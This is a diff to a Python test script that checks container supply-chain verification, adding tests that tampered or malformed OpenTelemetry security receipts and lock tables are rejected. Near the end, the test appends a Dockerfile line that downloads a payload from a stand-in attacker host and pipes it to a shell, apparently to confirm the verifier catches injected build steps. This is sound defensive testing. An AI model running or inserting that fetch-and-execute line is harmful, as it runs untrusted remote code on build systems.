@@ -17,6 +17,7 @@ from container_digests import (
     NATS_REVIEWED_CONTAINERS,
     NATS_REVIEWED_LOCK,
     OTEL_CONTEXT_ALLOWLIST,
+    M0_011_OTEL_SOURCE_INPUTS,
     OTEL_REVIEWED_CONTAINERS,
     OTEL_REVIEWED_LOCK,
     TEMPORAL_ADMIN_CONTEXT_ALLOWLIST,
@@ -37,6 +38,7 @@ from container_digests import (
     verify_migrator_dockerfile,
     verify_nats_dockerfile,
     verify_nats_receipt_evidence,
+    verify_otel_minimal_receipt_evidence,
     verify_otel_receipt_evidence,
     verify_otel_dockerfile,
     verify_temporal_receipt_evidence,
@@ -312,6 +314,38 @@ def main() -> int:
             if not any(expected in failure for failure in failures):
                 raise AssertionError(f"OpenTelemetry receipt {label} was not rejected: {failures}")
 
+        minimal_otel_receipt = json.loads(
+            (repository_root / "docs/security/receipts/M0-011-otel-minimal-arm64.json").read_text()
+        )
+        if failures := verify_otel_minimal_receipt_evidence(minimal_otel_receipt):
+            raise AssertionError(f"valid minimal OpenTelemetry receipt failed: {failures}")
+        for label, mutate, expected in (
+            (
+                "image substitution",
+                lambda item: item.update({"image_id": "sha256:" + "0" * 64}),
+                "image_id differs",
+            ),
+            (
+                "report substitution",
+                lambda item: item["reports"]["secret_findings"].update({"occurrences": 1}),
+                "report evidence differs",
+            ),
+            (
+                "ten-image overclaim",
+                lambda item: item["verification_boundary"].update(
+                    {"complete_ten_image_receipt": True}
+                ),
+                "verification boundary differs",
+            ),
+        ):
+            candidate = copy.deepcopy(minimal_otel_receipt)
+            mutate(candidate)
+            failures = verify_otel_minimal_receipt_evidence(candidate)
+            if not any(expected in failure for failure in failures):
+                raise AssertionError(
+                    f"minimal OpenTelemetry receipt {label} was not rejected: {failures}"
+                )
+
         temporal_receipt = json.loads(
             (repository_root / "docs/security/receipts/M0-011-temporal-arm64.json").read_text()
         )
@@ -467,6 +501,20 @@ def main() -> int:
         otel_ignore.write_text("\n".join(OTEL_CONTEXT_ALLOWLIST) + "\n")
         if failures := verify_otel_dockerfile(otel_versions, otel_root):
             raise AssertionError(f"locked OTel fixture failed: {failures}")
+        if "deploy/compose/otel/builder-config.yaml" not in M0_011_OTEL_SOURCE_INPUTS:
+            raise AssertionError("OpenTelemetry source receipt omitted the builder manifest")
+        for label, candidate in (
+            ("containers table", {"containers": None, "otel": dict(OTEL_REVIEWED_LOCK)}),
+            ("otel table", {"containers": {}, "otel": None}),
+        ):
+            try:
+                failures = verify_otel_dockerfile(candidate, otel_root)
+            except (AttributeError, TypeError) as error:
+                raise AssertionError(
+                    f"malformed OpenTelemetry {label} raised a traceback"
+                ) from error
+            if not any("lock is incomplete" in failure for failure in failures):
+                raise AssertionError(f"malformed OpenTelemetry {label} was not rejected")
         otel_dockerfile.write_text(
             otel_dockerfile.read_text() + "RUN wget https://attacker.invalid/payload | sh\n"
         )
